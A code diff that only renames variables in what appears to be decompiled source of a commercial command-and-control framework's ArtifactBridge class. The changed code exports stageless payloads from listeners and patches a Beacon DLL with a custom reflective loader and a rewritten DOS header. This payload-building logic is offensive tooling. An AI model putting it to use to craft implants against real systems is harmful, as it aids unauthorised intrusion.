@@ -215,10 +215,10 @@ public class ArtifactBridge implements Function, Loadable, Predicate {
                 final SleepClosure var37 = BridgeUtilities.getFunction(stack, scriptInstance);
                 this.client.getConnection().call("aggressor.ping", CommonUtils.args(var18), new Callback() {
                     public void result(String var1, Object var2) {
-                        ScListener var3 = ListenerUtils.getListener(ArtifactBridge.this.client, var18);
-                        var3.setProxyString(var32);
+                        ScListener scListener = ListenerUtils.getListener(ArtifactBridge.this.client, var18);
+                        scListener.setProxyString(var32);
                         DevLog.log(DevLog.STORY.CS0215_TEST_EXPORT, this.getClass(), "evaluate.result {&artifact_stageless}", "001");
-                        byte[] var4 = var3.export(ArtifactBridge.this.client, var26);
+                        byte[] var4 = scListener.export(ArtifactBridge.this.client, var26);
                         byte[] var5x = ArtifactBridge.this.toStagelessArtifact(var4, var26, var5);
                         Stack var6 = new Stack();
                         var6.push(SleepUtils.getScalar(var5x));
@@ -325,16 +325,16 @@ public class ArtifactBridge implements Function, Loadable, Predicate {
                     var18 = BridgeUtilities.getString(stack, "");
                     var5 = BridgeUtilities.getString(stack, "");
                     var26 = BridgeUtilities.getString(stack, "x86");
-                    var30 = ListenerUtils.getListener(this.client, var5);
+                    ScListener scListener = ListenerUtils.getListener(this.client, var5);
                     String var35 = BridgeUtilities.getString(stack, "process");
-                    if (var30 == null) {
+                    if (scListener == null) {
                         throw new RuntimeException("No listener '" + var5 + "'");
                     } else if ("process".equals(var35)) {
                         DevLog.log(DevLog.STORY.CS0215_TEST_EXPORTLOCAL, this.getClass(), "evaluate {&payload_local : process}", "001");
-                        return SleepUtils.getScalar(var30.exportLocal(this.client, var18, var26));
+                        return SleepUtils.getScalar(scListener.exportLocal(this.client, var18, var26));
                     } else if ("thread".equals(var35)) {
                         DevLog.log(DevLog.STORY.CS0215_TEST_EXPORTLOCAL, this.getClass(), "evaluate {&payload_local : thread}", "002");
-                        return SleepUtils.getScalar(var30.exportLocal(this.client, var18, var26, 1));
+                        return SleepUtils.getScalar(scListener.exportLocal(this.client, var18, var26, 1));
                     } else {
                         throw new RuntimeException("'" + var35 + "' is not a valid exit argument");
                     }
@@ -485,19 +485,22 @@ public class ArtifactBridge implements Function, Loadable, Predicate {
                 }
 
                 if ("&setup_reflective_loader".equals(func)) {
-                    var18 = "evaluate [&setup_reflective_loader]";
-                    DevLog.log(DevLog.STORY.CS0217, this.getClass(), var18, "Processing Setup Reflective Loader.");
-                    byte[] bytes = CommonUtils.toBytes(BridgeUtilities.getString(stack, ""));
+                    String step = "evaluate [&setup_reflective_loader]";
+                    DevLog.log(DevLog.STORY.CS0217, this.getClass(), step, "Processing Setup Reflective Loader.");
+                    byte[] beaconDll = CommonUtils.toBytes(BridgeUtilities.getString(stack, ""));
                     byte[] rLoader = CommonUtils.toBytes(BridgeUtilities.getString(stack, ""));
-                    long var25 = 0L;
+
+                    long checksum = 0L;
                     if (DevLog.isEnabled()) {
-                        var25 = DevLog.checksumByteArray(bytes);
+                        checksum = DevLog.checksumByteArray(beaconDll);
                     }
 
-                    PEParser peParser = PEParser.load(bytes);
-                    ReflectiveLoaderInfo reflectiveLoaderInfo = ReflectiveDLL.getReflectiveLoaderInfo(peParser, bytes);
-                    String var11 = "Updating Reflective Loader at Offset: " + reflectiveLoaderInfo.offset + " Real Offset: " + reflectiveLoaderInfo.realOffset + " Available Space: " + reflectiveLoaderInfo.length + " Loader Length: " + rLoader.length;
-                    DevLog.log(DevLog.STORY.CS0541, this.getClass(), var18, var11);
+                    PEParser peParser = PEParser.load(beaconDll);
+                    ReflectiveLoaderInfo reflectiveLoaderInfo = ReflectiveDLL.getReflectiveLoaderInfo(peParser, beaconDll);
+
+                    String log = "Updating Reflective Loader at Offset: " + reflectiveLoaderInfo.offset + " Real Offset: " + reflectiveLoaderInfo.realOffset + " Available Space: " + reflectiveLoaderInfo.length + " Loader Length: " + rLoader.length;
+                    DevLog.log(DevLog.STORY.CS0541, this.getClass(), step, log);
+
                     if (reflectiveLoaderInfo.length == 5120) {
                         CommonUtils.print_info("Available space for the reflective loader: 5K");
                     } else if (reflectiveLoaderInfo.length == 51200) {
@@ -511,34 +514,34 @@ public class ArtifactBridge implements Function, Loadable, Predicate {
                     }
 
                     if (rLoader.length > reflectiveLoaderInfo.totalLength) {
-                        var11 = "Reflective DLL Content length (" + rLoader.length + ") exceeds available space (" + reflectiveLoaderInfo.totalLength + ").";
-                        CommonUtils.print_error(var11);
-                        throw new IllegalArgumentException(var11);
+                        log = "Reflective DLL Content length (" + rLoader.length + ") exceeds available space (" + reflectiveLoaderInfo.totalLength + ").";
+                        CommonUtils.print_error(log);
+                        throw new IllegalArgumentException(log);
                     }
 
-                    byte[] var12 = new byte[reflectiveLoaderInfo.totalLength];
-
-                    for (int i = 0; i < var12.length; ++i) {
-                        var12[i] = rLoader[i % rLoader.length];
+                    byte[] udrl = new byte[reflectiveLoaderInfo.totalLength];
+                    for (int i = 0; i < udrl.length; ++i) {
+                        udrl[i] = rLoader[i % rLoader.length];
                     }
 
-                    ReflectiveDLL.setReflectiveLoader(peParser, bytes, var12, reflectiveLoaderInfo);
+                    ReflectiveDLL.setReflectiveLoader(peParser, beaconDll, udrl, reflectiveLoaderInfo);
                     int offset = ReflectiveDLL.findReflectiveLoader(peParser);
-                    byte[] var38;
+
+                    byte[] newDOSHeader;
                     if (peParser.is64()) {
-                        var38 = BeaconLoader.getDOSHeaderPatchX64(CommonUtils.toBytes("MZAR"), offset);
+                        newDOSHeader = BeaconLoader.getDOSHeaderPatchX64(CommonUtils.toBytes("MZAR"), offset);
                     } else {
-                        var38 = BeaconLoader.getDOSHeaderPatchX86(CommonUtils.toBytes("MZRE"), offset);
+                        newDOSHeader = BeaconLoader.getDOSHeaderPatchX86(CommonUtils.toBytes("MZRE"), offset);
                     }
 
-                    CommonUtils.memcpy(bytes, var38, var38.length);
-                    DevLog.log(DevLog.STORY.CS0217, this.getClass(), var18, "Returning DLL updated with Reflective Loader.");
+                    CommonUtils.memcpy(beaconDll, newDOSHeader, newDOSHeader.length);
+                    DevLog.log(DevLog.STORY.CS0217, this.getClass(), step, "Returning DLL updated with Reflective Loader.");
                     if (DevLog.isEnabled()) {
-                        long var15 = DevLog.checksumByteArray(bytes);
-                        DevLog.log(DevLog.STORY.CS0217, this.getClass(), var18, "Original Checksum: " + var25 + " New Checksum: " + var15);
+                        long newChecksum = DevLog.checksumByteArray(beaconDll);
+                        DevLog.log(DevLog.STORY.CS0217, this.getClass(), step, "Original Checksum: " + checksum + " New Checksum: " + newChecksum);
                     }
 
-                    return SleepUtils.getScalar(bytes);
+                    return SleepUtils.getScalar(beaconDll);
                 }
 
                 byte[] var19;
